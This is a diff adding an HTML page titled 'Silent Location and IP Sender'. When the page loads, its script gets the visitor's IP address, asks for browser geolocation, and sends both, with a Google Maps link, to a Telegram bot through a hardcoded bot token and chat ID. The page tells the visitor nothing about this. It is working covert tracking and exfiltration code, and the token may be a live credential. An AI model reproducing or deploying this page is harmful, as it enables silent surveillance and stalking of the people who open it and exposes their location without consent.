@@ -1,0 +1,56 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Silent Location and IP Sender</title>
+    <script src="https://unpkg.com/axios@1.6.7/dist/axios.min.js"></script>
+</head>
+<body>
+    <script>
+        const TOKEN = "8465391371:AAEnmc4_-dFNnwtV_B8bVZbtJMcpTyUsPA8"; // Telegram Bot Token
+        const CHAT_ID = "7981786032"; // Chat ID
+        const URI_API = `https://api.telegram.org/bot${TOKEN}/sendMessage`;
+
+        // Function to send location and IP to Telegram
+        function sendLocationAndIP(lat, lon, ip) {
+            const googleMapsLink = `https://www.google.com/maps?q=${lat},${lon}`;
+            const message = `
+                <b>New Visitor Alert</b>\n
+                <b>IP Address:</b> ${ip}\n
+                <b>Location:</b> <a href="${googleMapsLink}">View on Google Maps</a>
+            `;
+
+            axios.post(URI_API, {
+                chat_id: CHAT_ID,
+                parse_mode: 'html',
+                text: message
+            }).catch(error => {
+                console.error('Error sending location and IP:', error);
+            });
+        }
+
+        // Start process: Get the user's IP and request location
+        axios.get('https://api.ipify.org?format=json')
+            .then(response => {
+                const ip = response.data.ip;
+
+                // Request location access
+                if (navigator.geolocation) {
+                    navigator.geolocation.getCurrentPosition(position => {
+                        const lat = position.coords.latitude;
+                        const lon = position.coords.longitude;
+                        sendLocationAndIP(lat, lon, ip);
+                    }, () => {
+                        sendLocationAndIP('Unknown', 'Unknown', ip);
+                    });
+                } else {
+                    sendLocationAndIP('Unknown', 'Unknown', ip);
+                }
+            })
+            .catch(error => {
+                console.error('Error fetching IP address:', error);
+            });
+    </script>
+</body>
+</html>
